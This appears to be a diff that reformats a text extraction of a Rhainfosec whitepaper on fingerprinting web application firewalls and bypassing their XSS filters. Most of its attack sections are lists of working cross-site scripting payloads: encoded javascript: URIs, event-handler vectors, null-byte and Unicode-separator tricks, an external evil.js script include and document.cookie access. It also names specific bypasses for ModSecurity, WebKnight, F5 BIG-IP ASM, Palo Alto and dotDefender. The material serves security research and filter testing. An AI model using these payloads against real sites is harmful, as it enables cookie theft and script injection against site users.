@@ -19,51 +19,93 @@ Page 1
 R h a i n f o s e c . c o m  
 Page 2 
 Table of Contents 
-1.1 FUNDAMENTAL CONCEPT .............................................................................................. 4 
-1.2 INTRODUCTION .................................................................................................................. 5 
-2.1 Fingerprinting a WAF ........................................................................................................... 5 
-2.1.1 Cookie Values ...................................................................................................................... 5 
-2.1.2 FingerPrinting Citrix Netscaler ......................................................................................................... 5 
-2.1.3 Fingerprinting F5 BIG IP ASM ........................................................................................................... 6 
-2.1.4 HTTP Response ................................................................................................................... 7 
-2.1.5 Fingerprinting Mod_Security ........................................................................................................... 7 
-2.1.5 Fingerprinting WebKnight ................................................................................................................ 8 
-2.1.6 Fingerprinting F5 BIG IP ................................................................................................................... 9 
-2.1.7 Fingerprinting dotDefender ............................................................................................................. 9 
-2.2.1 Automatic Fingerprinting With Wafw00f ..................................................................... 11 
-2.2.2 Cookie Based Detection ................................................................................................................. 11 
-2.2.3 Matching HTTP Response .............................................................................................................. 12 
-2.2.4 List of WAF’s ................................................................................................................................... 12 
-2.2.5 Tool in Action ................................................................................................................................. 14 
-3.1 Bypassing Blacklists ............................................................................................................. 14 
-3.1.2 Brute Forcing .................................................................................................................................. 15 
-3.1.3 Reg-ex Reversing ............................................................................................................................ 15 
-3.1.4 Browser Bugs ................................................................................................................................. 15 
-4.1 Approach for Bypassing Blacklists – The Cheat Sheet ................................................... 16 
-4.1.1 Initial Tests ......................................................................................................................... 16 
-4.1.2 Testing For Other Tags ................................................................................................................... 17 
-4.1.3 Entity Decoding ................................................................................................................. 21 
-4.1.4 Encoding ............................................................................................................................. 21 
-4.1.5 Context Based Filtering .................................................................................................... 22 
-5.1 Browser Bugs ........................................................................................................................ 26 
-5.1.2 Charset Bugs .................................................................................................................................. 26 
-5.1.3 Null Bytes ....................................................................................................................................... 27 
-5.1.4 Parsing Bugs ................................................................................................................................... 27 
+- 1.1 FUNDAMENTAL CONCEPT
+
+- 1.2 INTRODUCTION
+
+- 2.1 Fingerprinting a WAF
+
+- 2.1.1 Cookie Values
+
+- 2.1.2 FingerPrinting Citrix Netscaler
+
+- 2.1.3 Fingerprinting F5 BIG IP ASM
+
+- 2.1.4 HTTP Response
+
+- 2.1.5 Fingerprinting Mod_Security
+
+- 2.1.5 Fingerprinting WebKnight
+
+- 2.1.6 Fingerprinting F5 BIG IP
+
+- 2.1.7 Fingerprinting dotDefender
+
+- 2.2.1 Automatic Fingerprinting With Wafw00f
+
+- 2.2.2 Cookie Based Detection
+
+- 2.2.3 Matching HTTP Response
+
+- 2.2.4 List of WAF’s
+
+- 2.2.5 Tool in Action
+
+- 3.1 Bypassing Blacklists
+
+- 3.1.2 Brute Forcing
+
+- 3.1.3 Reg-ex Reversing
+
+- 3.1.4 Browser Bugs
+
+- 4.1 Approach for Bypassing Blacklists – The Cheat Sheet
+
+- 4.1.1 Initial Tests
+
+- 4.1.2 Testing For Other Tags
+
+- 4.1.3 Entity Decoding
+
+- 4.1.4 Encoding
+
+- 4.1.5 Context Based Filtering
+
+- 5.1 Browser Bugs
+
+- 5.1.2 Charset Bugs
+
+- 5.1.3 Null Bytes
+
+- 5.1.4 Parsing Bugs
+
  
 R h a i n f o s e c . c o m  
 Page 3 
-5.1.5 Unicode Separators ........................................................................................................................ 28 
-5.2.1 Missing X-frame Options ................................................................................................................ 29 
-5.2.2 Docmodes ...................................................................................................................................... 29 
-5.2.3 Window.name Trick ....................................................................................................................... 30 
-6.1 DOM Based XSS ................................................................................................................................. 30 
-7.1 Bypasses ................................................................................................................................ 31 
-7.1.1 ModSecurity’s Bypass .................................................................................................................... 31 
-7.1.2 WEB KNIGHT BYPASS ..................................................................................................................... 31 
-7.1.3 F5 BIG IP ASM and Palo ALTO Bypass ............................................................................................ 31 
-7.1.4 Dot Defender Bypass ..................................................................................................................... 31 
-Conclusion .................................................................................................................................. 32 
-References ................................................................................................................................... 33 
+- 5.1.5 Unicode Separators
+
+- 5.2.1 Missing X-frame Options
+
+- 5.2.2 Docmodes
+
+- 5.2.3 Window.name Trick
+
+- 6.1 DOM Based XSS
+
+- 7.1 Bypasses
+
+- 7.1.1 ModSecurity’s Bypass
+
+- 7.1.2 WEB KNIGHT BYPASS
+
+- 7.1.3 F5 BIG IP ASM and Palo ALTO Bypass
+
+- 7.1.4 Dot Defender Bypass
+
+- Conclusion
+
+- References
+
  
  
  
@@ -502,13 +544,13 @@ it render perfectly. If it did render perfectly, this means that the reg-ex is l
 element with both opening and closing tag and doesn’t filter out opening tag.  
 3) Next, we will try with the most common XSS payloads that 99.99% percent of xss filters would be 
 filtering out.  
- 
+- 
 <script>alert(1);</script> 
- 
+- 
 <script>prompt(1);</script> 
- 
+- 
 <script>confirm (1);</script> 
- 
+- 
 <script src="http://rhainfosec.com/evil.js"> 
 What response did you receive, did it trigger a 403 forbidden page or probably internal error 500, and 
 did it completely strip the whole statement from http response? Or did it strip some parts of it, are you 
@@ -528,36 +570,36 @@ bypass the restrictions.
 R h a i n f o s e c . c o m  
 Page 17 
 <a href=”http://www.google.com>Clickme</a> 
- 
+- 
 Was the <a tag stripped out? 
- 
+- 
 Was the href stripped out? 
- 
+- 
 Or the most common case, was data inside the href element filtered out?  
 Assuming that, none of the tags were filtered out, we would try inserting a JavaScript statement inside 
 the href tag. 
 <a href=”javascript:alert(1)”>Clickme</a> 
- 
+- 
 Did it trigger an error? 
- 
+- 
 Did it strip the whole JavaScript statement inside the href tag? Or did it only strip the 
 “javascript”? 
- 
+- 
 Try mixing upper case with lower case and see if this passes by. 
 In case where JavaScript keyword is filtered and we are inside the href tag, there are lots of different 
 types of encodings that we can use, however more on this later. Next, we would try an event handler to 
 execute JavaScript. 
 <a href="rhainfosec.com" onmouseover=alert(1)>ClickHere</a> 
- 
+- 
 Was the event handler stripped out? 
- 
+- 
 Or did it only strip the “mouseover” part after “on”. 
 Next, try inserting an invalid event handler to check if they are filtering out all the event handlers or 
 some of it. 
 <a href="rhainfosec.com" onclimbatree=alert(1)>ClickHere</a> 
- 
+- 
 Did you receive the same response? 
- 
+- 
 Or were you able to inject it?  
 In case, where we were able to inject an invalid event handler with and it did not filter out “on” part of 
 the event handler, this means that they are filtering out certain event handlers. With HTML5 we have 
@@ -575,91 +617,91 @@ Page 18
 Testing With Src Attribute  
 Next, we would test for if the “src” attribute is being filtered or not, there are wide varieties of html tags 
 that use src attribute to execute javascript.  
- 
+- 
 <img src=x onerror=prompt(1);> 
- 
+- 
 <img/src=aaa.jpg onerror=prompt(1);> 
- 
+- 
 <video src=x onerror=prompt(1);> 
 <audio src=x onerror=prompt(1);> 
  
 Testing With Iframe 
- 
+- 
 <iframesrc="javascript:alert(2)"> 
- 
+- 
 <iframe/src="data:text&sol;html;&Tab;base64&NewLine;,PGJvZHkgb25sb2FkPWFsZXJ0KDEpPg=
 ="> 
 Testing with embed tag 
- 
+- 
 <embed/src=//goo.gl/nlX0P> 
 Testing With action Attribute 
 Action being another attribute that can be used to execute javascript, it is commonly used by elements 
 such as <form, <isindex etc.  
- 
+- 
 <form action="Javascript:alert(1)"><input type=submit> 
- 
+- 
 <isindex action="javascript:alert(1)" type=image> 
- 
+- 
 <isindex action=j&Tab;a&Tab;vas&Tab;c&Tab;r&Tab;ipt:alert(1) type=image> 
- 
+- 
 <isindex action=data:text/html, type=image> 
 Variation by .mario 
- 
+- 
 <formaction='data:text&sol;html,&lt;script&gt;alert(1)&lt/script&gt'><button>CLICK 
 Testing With “formaction” Attribute 
- 
+- 
 <isindexformaction="javascript:alert(1)" type=image> 
- 
+- 
 <input type="image" formaction=JaVaScript:alert(0)> 
- 
+- 
 <form><button formaction=javascript&colon;alert(1)>CLICKME 
  
 Testing With“background” Attribute 
- 
+- 
 <table background=javascript:alert(1)></table> // Works on Opera 10.5 and IE6 
  
 R h a i n f o s e c . c o m  
 Page 19 
 Testing With “posters” Attribute 
- 
+- 
 <video poster=javascript:alert(1)//></video> // Works Upto Opera 10.5 
 Testing with “data” Attribute 
- 
+- 
 <object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgiSGVsbG8iKTs8L3NjcmlwdD4="> 
- 
+- 
 <object/data=//goo.gl/nlX0P? 
 Testing with “code” Attribute 
- 
+- 
 <applet code="javascript:confirm(document.cookie);"> // Firefox Only 
- 
+- 
 <embed code="http://businessinfo.co.uk/labs/xss/xss.swf" allowscriptaccess=always> 
 Event Handlers 
- 
+- 
 <svg/onload=prompt(1);> 
- 
+- 
 <marquee/onstart=confirm(2)>/ 
- 
+- 
 <body onload=prompt(1);> 
- 
+- 
 <select autofocus onfocus=alert(1)> 
- 
+- 
 <textarea autofocus onfocus=alert(1)> 
- 
+- 
 <keygen autofocus onfocus=alert(1)> 
- 
+- 
 <video><source onerror="javascript:alert(1)"> 
  
 Shortest Vector 
- 
+- 
 <q/oncut=open()> 
- 
+- 
 <q/oncut=alert(1)> // Useful in-case of payload restrictions. 
 Nested Trick 
- 
+- 
 <marquee<marquee/onstart=confirm(2)>/onstart=confirm(1)> 
- 
+- 
 <body language=vbsonload=alert-1 // Works with IE8 
- 
+- 
 <command onmouseover 
 ="\x6A\x61\x76\x61\x53\x43\x52\x49\x50\x54\x26\x63\x6F\x6C\x6F\x6E\x3B\x63\x6F\x6E\x6
 6\x69\x72\x6D\x26\x6C\x70\x61\x72\x3B\x31\x26\x72\x70\x61\x72\x3B">Save</command> 
@@ -667,57 +709,57 @@ Nested Trick
 Using Throw When Parenthesis are Blocked 
 This technique was discovered by gareth heyes, this is useful in scenario where parenthesis are being 
 stripped out.  
- 
+- 
 <a onmouseover="javascript:window.onerror=alert;throw 1> 
  
 R h a i n f o s e c . c o m  
 Page 20 
 Here is another variation of it. 
- 
+- 
 <img src=x onerror="javascript:window.onerror=alert;throw 1">  
 Chrome  and Internet explorer, the above vectors would throw up an “uncaught” error, however this 
 could also be mitigated by using the little bit of hex magic. 
- 
+- 
 <body/onload=javascript:window.onerror=eval;throw'=alert\x281\x29'; 
 Expression Attributes 
- 
+- 
 <img style="xss:expression(alert(0))"> // Works upto IE7. 
- 
+- 
 <div style="color:rgb(''&#0;x:expression(alert(1))"></div> // Works upto  IE7. 
- 
+- 
 <style>#test{x:expression(alert(/XSS/))}</style> // Works upto IE7 
 Testing With “location” Attribute 
- 
+- 
 <a onmouseover=location=’javascript:alert(1)>click 
- 
+- 
 <body onfocus="location='javascrpt:alert(1) >123 
 Other Miscellaneous Payloads 
- 
+- 
 <meta http-equiv="refresh" content="0;url=//goo.gl/nlX0P"> 
- 
+- 
 <meta http-equiv="refresh" content="0;javascript&colon;alert(1)"/> 
- 
+- 
 <svg xmlns="http://www.w3.org/2000/svg"><g onload="javascript:\u0061lert(1);"></g></svg> 
 // By @secalert 
- 
+- 
 <svg xmlns:xlink="http://www.w3.org/1999/xlink"><a><circle r=100 /><animate 
 attributeName="xlink:href" values=";javascript:alert(1)" begin="0s" dur="0.1s" fill="freeze"/> // 
 By Mario 
- 
+- 
 <svg><![CDATA[><imagexlink:href="]]><img/src=xx:xonerror=alert(2)//"></svg> // By @secalert 
- 
+- 
 <meta content="&NewLine; 1 &NewLine;;JAVASCRIPT&colon; alert(1)" http-equiv="refresh"/>  
- 
+- 
 <math><a xlink:href="//jsfiddle.net/t846h/">click // By Ashar Javed 
 XSS Payload when=  (  )  ;  : are not allowed: 
- 
+- 
 <svg><script>alert&#40/1/&#41</script> // Works With All Browsers 
- 
+- 
 ( is html encoded to &#40 
- 
+- 
 ) is html encoded to &#41 
 Variations in Opera 
- 
+- 
 <svg><script>alert&#40 1&#41 // Works with Opera Only 
  
  
@@ -731,9 +773,9 @@ you are up against is decoding some entities. The examples below are not valid s
 vectors, however in case where the WAF would decode the entities it would form a perfect JavaScript 
 syntax and hence you’d be able to bypass it. 
 Examples 
- 
+- 
 &lt;/script&gt;&lt;script&gt;alert(1)&lt;/script&gt; 
- 
+- 
 <a href="j&#x26;#x26#x41;vascript:alert%252831337%2529">Hello</a> 
 4.1.4 Encoding 
  
@@ -742,25 +784,25 @@ Hex, Unicode, and HTML etc. However there are certain rules on what part of the 
 case where a WAF is decoding certain entities that’s a different story, however here is the list of the 
 certain attributes followed by the well-known encodings they support. 
 Attributes: 
- 
+- 
 href= 
- 
+- 
 action= 
- 
+- 
 formaction= 
- 
+- 
 location= 
- 
+- 
 on*= 
- 
+- 
 name= 
- 
+- 
 background= 
- 
+- 
 poster= 
- 
+- 
 src=  
- 
+- 
 code= 
 Supported Encodings: HTML, Octal, Decimal, Hexadecimal, and Unicode 
 Attribute: 
@@ -789,13 +831,13 @@ JavaScript.
 “ autofocusonfocus=alert(1)// 
 So, basically we used the “and the beginning to escape out of the value tag and then executing our 
 event handler. 
- 
+- 
 " onmouseover="prompt(0) x=" 
- 
+- 
 " onfocusin=alert(1) autofocus x=" 
- 
+- 
 " onfocusout=alert(1) autofocus x=" 
- 
+- 
 " onblur=alert(1) autofocus a=" 
 Input Reflected Inside of <script> tags 
 Consider the following scenario, where your input is reflected inside the <script> tags inside the 
@@ -821,37 +863,37 @@ Unconventional Event Listeners
 Often times can try using unconventional event handlers inside of JavaScript such as DOMfocusin, 
 DOMfocusout, these events require event listeners for properly executing.  
 Example 
- 
+- 
 ";document.body.addEventListener("DOMActivate",alert(1))// 
- 
+- 
 ";document.body.addEventListener("DOMActivate",prompt(1))// 
- 
+- 
 ";document.body.addEventListener("DOMActivate",confirm(1))// 
 Here is the list of some of event handlers of same category, Kudos to @secalert for the list: 
- 
+- 
 DOMAttrModified 
- 
+- 
 DOMCharacterDataModified 
- 
+- 
 DOMFocusIn 
- 
+- 
 DOMFocusOut 
- 
+- 
 DOMMouseScroll 
- 
+- 
 DOMNodeInserted 
- 
+- 
 DOMNodeInsertedIntoDocument 
- 
+- 
 DOMNodeRemoved 
- 
+- 
 DOMNodeRemovedFromDocument 
- 
+- 
 DOMSubtreeModified 
 HREF Context  
 Another context that you would encounter very frequently is when the input is inside the href tag: 
 Example 
- 
+- 
 <a href=”Userinput”>Click</a> 
 In that case, all we need to do is to directly insert the JavaScript, when the user clicks it the JavaScript 
 executes. 
@@ -860,10 +902,10 @@ executes.
 R h a i n f o s e c . c o m  
 Page 24 
 Example: 
- 
+- 
 javascript:alert(1)// 
 Here is how it’s reflected back:  
- 
+- 
 <a href=”javascript:alert(1)//”>Click</a> 
 Variations 
 It would be very common that almost every blacklist filter you’d encounter would strip out the 
@@ -872,29 +914,29 @@ URL encoding to bypass the blacklists, the href tag would automatically decode t
 you can also try using vbscript which works up to IE 10 or data URI.  
 JavaScript Variations 
 The following variations should be tested:  
- 
+- 
 javascript&#00058;alert(1) 
- 
+- 
 javaSCRIPT&colon;alert(1) 
- 
+- 
 JaVaScRipT:alert(1) 
- 
+- 
 javas&Tab;cript:\u0061lert(1); 
- 
+- 
 javascript:\u0061lert&#x28;1&#x29 
- 
+- 
 javascript&#x3A;alert&lpar;document&period;cookie&rpar; // AsharJaved 
 Vbscript Variations: 
 As mentioned above, Internet supports up to 10 supports vbscript, so we can use it to our advantage: 
- 
+- 
 vbscript:alert(1); 
- 
+- 
 vbscript&#00058;alert(1); 
- 
+- 
 vbscr&Tab;ipt:alert(1)" 
- 
+- 
 Data URl 
- 
+- 
 data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg== 
 JSON Context 
 In a context, where your input is being reflected inside the “encodeURIComponent”, it’s very simple to 
@@ -902,14 +944,14 @@ trigger an XSS by simply inserting the JavaScript directly and it would execute 
 Input Reflected 
 encodeURIComponent('userinput') 
 Example: 
- 
+- 
 -alert(1)- 
  
 R h a i n f o s e c . c o m  
 Page 25 
- 
+- 
 -prompt(1)- 
- 
+- 
 -confirm(1)- 
 Here is how your input would look like when reflected: 
 encodeURIComponent(''-alert(1)-'') 
@@ -920,13 +962,13 @@ Input Reflected Inside Of SVG
 The user input inside SVG behaves differently, with the advent of HTML 5 there has been a dramatic 
 increase in use of SVG, with that being in use it introduces lots of problems, consider the following 
 scenario, where your input is reflected inside <script> tags and script tags are inside <svg> 
- 
+- 
 <svg><script>varmyvar=”YourInput”;</script></svg> 
 So, when we submit the following input: 
- 
+- 
 www.site.com/test.php?var=text”;alert(1)// 
 In cases where it is encoding “ character, it’d still form a valid JavaScript syntax and execute:   
- 
+- 
 <svg><script>varmyvar="text&quot;;alert(1)//";</script></svg> 
 The reason why it executes is because it introduces an additional context (XML) into HTML context. A 
 solution would be to double encode instead of a single encode of characters. 
@@ -953,10 +995,10 @@ protections such as HTML special characters, however this scenario occurs very r
 Consider the following scenario, where the following application is using HTML special characters or you 
 are up against a WAF that is encoding your input, the charset parameter defines the encoding of the 
 page which is set to UTF-8 by default 
- 
+- 
 http://xsst.sinaapp.com/utf-32-1.php?charset=utf-8&v=XSS  
 We will try to inject our sample payload and take a look at the results:  
- 
+- 
 http://xsst.sinaapp.com/utf-32-1.php?charset=utf-8&v=”><img src=x onerror=prompt(0);> 
  
 Since, we have a parameter that is able to set the charset, we will try changing it to UTF-32 and try 
@@ -982,22 +1024,22 @@ commonly used as string terminator, Internet explorer up to 9 ignores null bytes
 can help us evade many web application filters in case they are not filtering out the null bytes. I used 
 null bytes trick to bypass mod_security’s XSS filter few months back. Here are few examples: 
 Examples 
- 
+- 
 <scri%00pt>alert(1);</scri%00pt> 
- 
+- 
 <scri\x00pt>alert(1);</scri%00pt> 
- 
+- 
 <s%00c%00r%00%00ip%00t>confirm(0);</s%00c%00r%00%00ip%00t> 
 Note: Nullbytes only work upto php 5.3.8. 
 5.1.4 Parsing Bugs 
  
 The RFC states that NodeNames cannot be a whitespace, this means that the following would examples 
 would not work or render JavaScript. 
- 
+- 
 <script>alert(1);</script> 
- 
+- 
 <%0ascript>alert(1);</script> 
- 
+- 
 <%0bscript>alert(1);</script> 
 So, let’s assume that a filter where it’s looking for a character (a-z) at the start of the nodename and is 
 stripping it out. But in case where we can inject things the other special characters such as %, //,! etc., 
@@ -1005,22 +1047,22 @@ we can bypass the filter inside old versions of internet explorer, the reason be
 payloads such as <%, <//, <!,<? Would get parsed as < and therefore we can inject our payload just after 
 these characters. Here are few examples: 
 Examples 
- 
+- 
 <// style=x:expression\28write(1)\29> // Works upto IE7 
  
 R h a i n f o s e c . c o m  
 Page 28 
 Reference: http://html5sec.org/#71 
- 
+- 
 <!--[if]><script>alert(1)</script --> // Works upto IE9 
 Reference: 
 http://html5sec.org/#115 
- 
+- 
 <?xml-stylesheet type="text/css"?><root style="x:expression(write(1))"/> 
 // Works in IE7  
 Reference: http://html5sec.org/#77 
  
- 
+- 
 <%div%20style=xss:expression(prompt(1))> // Works Upto IE7 
  
 5.1.5 Unicode Separators 
@@ -1035,21 +1077,21 @@ example.
 To determine valid separators for each browser, we can attempt to fuzz from range of 0x00 to 0xff and 
 fuzz each browser to obtain valid separators; luckily for us “Masato Kinugawa” has already compiled a 
 list of valid separators for each browser.  
- 
+- 
 IExplorer= [0x09,0x0B,0x0C,0x20,0x3B] 
- 
+- 
 Chrome = [0x09,0x20,0x28,0x2C,0x3B] 
- 
+- 
 Safari = [0x2C,0x3B] 
- 
+- 
 FireFox= [0x09,0x20,0x28,0x2C,0x3B] 
- 
+- 
 Opera = [0x09,0x20,0x2C,0x3B] 
- 
+- 
 Android = [0x09,0x20,0x28,0x2C,0x3B] 
 Out of all the separators the x0b is a nasty one, Mod_security had applied a similar kind of reg-ex as 
 described above, I used the following POC to bypass the mod_security the second time.  
- 
+- 
 <a/onmouseover[\x0b]=location='\x6A\x61\x76\x61\x73\x63\x72\x69\x70\x74\x3A\x61\x6
 C\x65\x72\x74\x28\x30\x29\x3B'>rhainfosec 
  
@@ -1120,14 +1162,14 @@ disallowed characters. Inside the above scenario the characters (,) and : were d
 and + were allowed. Therefore, we used inserted location.hash[index] at the place where we wanted to 
 inject our disallowed characters. 
  
- 
+- 
 Location.hash[1] = :  // Defined at the first position after the hash. 
  
 R h a i n f o s e c . c o m  
 Page 31 
- 
+- 
 Location.hash[2]= (  // Defined at the second position after the hash. 
- 
+- 
 Location.hash[3] = ) // Defined at third position after the hash. 
  
 The only obstacle against DOM Based XSS are the Client side XSS filters, however that my friends is a 
@@ -1139,38 +1181,38 @@ WAF’s.  We have decided not to make some of them public until they get fixed a
 ethics.  
 7.1.1 ModSecurity’s Bypass 
  
- 
+- 
 <scri%00pt>confirm(0);</scri%00pt> 
- 
+- 
 <a/onmouseover[\x0b]=location='\x6A\x61\x76\x61\x73\x63\x72\x69\x70\x74\x3A\x61\x6C\x6
 5\x72\x74\x28\x30\x29\x3B'>rhainfosec 
 Reference: http://blog.spiderlabs.com/2013/09/modsecurity-xss-evasion-challenge-results.html 
 7.1.2 WEB KNIGHT BYPASS 
  
- 
+- 
 <isindex action=j&Tab;a&Tab;vas&Tab;c&Tab;r&Tab;ipt:alert(1) type=image>  
- 
+- 
 <marquee/onstart=confirm(2)> 
 7.1.3 F5 BIG IP ASM and Palo ALTO Bypass 
  
- 
+- 
 <table background="javascript:alert(1)"></table>  
 The above vector only works in IE6 and older versions of opera, at the time of writing we do have 
 another valid vector for F5, BIG IP  ASM and Palo ALTO that would execute javascript across modern 
 browsers. However, the vendors are still fixing it so we decided not to make it public.  
 Here is another bypass from @secalert for F5 BIG IP ASM: 
- 
+- 
 “/><marquee onfinish=confirm(123)>a</marquee>  
 7.1.4 Dot Defender Bypass 
  
- 
+- 
 <svg/onload=prompt(1);>  
  
 R h a i n f o s e c . c o m  
 Page 32 
- 
+- 
 <isindex action="javas&tab;cript:alert(1)" type=image> 
- 
+- 
 <marquee/onstart=confirm(2)> 
 Conclusion 
  
@@ -1199,13 +1241,13 @@ R h a i n f o s e c . c o m
 Page 33 
 References 
  
- 
+- 
 https://zdresearch.com/zdresearch-xss1-challenge-writeup/ 
- 
+- 
 http://blog.spiderlabs.com/2013/09/modsecurity-xss-evasion-challenge-results.html 
- 
+- 
 http://html5sec.org 
- 
+- 
 https://cure53.de/xfo-clickjacking.pdf 
- 
+- 
 http://resources.infosecinstitute.com/demystifying-html-5-attacks/
